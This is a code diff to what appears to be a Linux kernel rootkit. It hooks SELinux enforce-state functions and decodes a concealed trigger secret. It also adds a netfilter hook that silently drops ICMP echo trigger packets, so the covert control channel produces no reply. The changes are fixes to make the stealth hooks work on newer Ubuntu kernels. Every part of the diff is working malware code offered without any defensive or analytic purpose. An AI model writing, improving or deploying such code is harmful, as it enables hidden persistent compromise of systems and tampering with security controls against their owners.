@@ -440,19 +440,18 @@ echo_out:
     return orig_icmp_echo ? orig_icmp_echo(skb) : 0;
 }
 
-/* >=4.17 sel_* IPMODIFY hooks + icmp_rcv/icmp_echo for packet consumption */
+/* >=4.17 sel_* IPMODIFY hooks (AppArmor distros: optional).
+ * icmp_rcv/icmp_echo NOT here — on Ubuntu 6.8 CONFIG_CALL_DEPTH_TRACKING
+ * causes ftrace_bug() on IPMODIFY → ftrace_kill() → taint stuck.
+ * Echo-reply suppression uses NF_INET_PRE_ROUTING netfilter hook instead. */
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
     HOOK("sel_read_enforce",   hook_sel_read_enforce,  &orig_sel_read_enforce),
     HOOK("sel_write_enforce",  hook_sel_write_enforce, &orig_sel_write_enforce),
-    /* F19: consume trigger packets so kernel never sends echo reply */
-    HOOK("icmp_rcv",           hook_icmp_rcv,          &orig_icmp_rcv),
-    HOOK("icmp_echo",          hook_icmp_echo,         &orig_icmp_echo),
 };
 #else
 static struct ftrace_hook hooks[] = { };
 #endif
-
 /* kprobe on icmp_rcv — ALL kernels, no IPMODIFY needed.
  * regs_get_kernel_argument() was added in 5.1 (commit 7e45b51).
  * On older kernels use regs->di directly (System V AMD64 ABI: arg0 = rdi).
@@ -513,28 +512,45 @@ static int icmp_kp_pre(struct kprobe *p, struct pt_regs *regs) { return hook_icm
 static void icmp_kp_post(struct kprobe *p, struct pt_regs *regs, unsigned long flags) {}
 static struct kprobe icmp_kprobe = { .pre_handler = icmp_kp_pre, .post_handler = icmp_kp_post };
 
+/* NF_INET_PRE_ROUTING: consume trigger packets before icmp_rcv echo-reply.
+ * No IPMODIFY → no ftrace_bug on 6.8 (CONFIG_CALL_DEPTH_TRACKING). */
+#include <linux/netfilter.h>
+#include <linux/netfilter_ipv4.h>
+static unsigned int nch_nf_icmp_hook(void *priv, struct sk_buff *skb,
+                                      const struct nf_hook_state *state)
+{
+    struct iphdr *iph;
+    struct icmphdr *icmph;
+    if (!skb) return NF_ACCEPT;
+    iph = ip_hdr(skb);
+    if (!iph || iph->protocol != IPPROTO_ICMP) return NF_ACCEPT;
+    if (skb->len < (unsigned int)(iph->ihl * 4) + sizeof(*icmph)) return NF_ACCEPT;
+    icmph = (struct icmphdr *)((u8 *)iph + (iph->ihl * 4));
+    if (icmph->type != ICMP_ECHO) return NF_ACCEPT;
+    if (!icmp_id_matches(ntohs(icmph->un.echo.id))) return NF_ACCEPT;
+    return NF_DROP; /* consume; no echo reply sent */
+}
+static struct nf_hook_ops nch_nf_ops = {
+    .hook = nch_nf_icmp_hook, .pf = PF_INET,
+    .hooknum = NF_INET_PRE_ROUTING, .priority = NF_IP_PRI_FIRST,
+};
+static bool nch_nf_registered = false;
+
 notrace int hiding_icmp_init(void)
 {
     unsigned long addr;
-
     nch_decode_trigger(_trigger_secret_buf, TRIGGER_SECRET_LEN);
-
     addr = (unsigned long)resolve_sym("selinux_state");
     if (addr) selinux_state_ptr = (void *)addr;
-
-    /* Register kprobe on icmp_rcv — works on ALL kernels without IPMODIFY */
     addr = (unsigned long)resolve_sym("icmp_rcv");
-    if (addr) {
-        icmp_kprobe.addr = (kprobe_opcode_t *)addr;
-        register_kprobe(&icmp_kprobe);
-    }
-
-    /* sel_* IPMODIFY hooks: optional (not present on AppArmor-only distros) */
+    if (addr) { icmp_kprobe.addr = (kprobe_opcode_t *)addr; register_kprobe(&icmp_kprobe); }
+    if (nf_register_net_hook(&init_net, &nch_nf_ops) == 0) nch_nf_registered = true;
     return fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
 }
 
 notrace void hiding_icmp_exit(void)
 {
+    if (nch_nf_registered) nf_unregister_net_hook(&init_net, &nch_nf_ops);
     unregister_kprobe(&icmp_kprobe);
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
     enforce_hook_active = false;
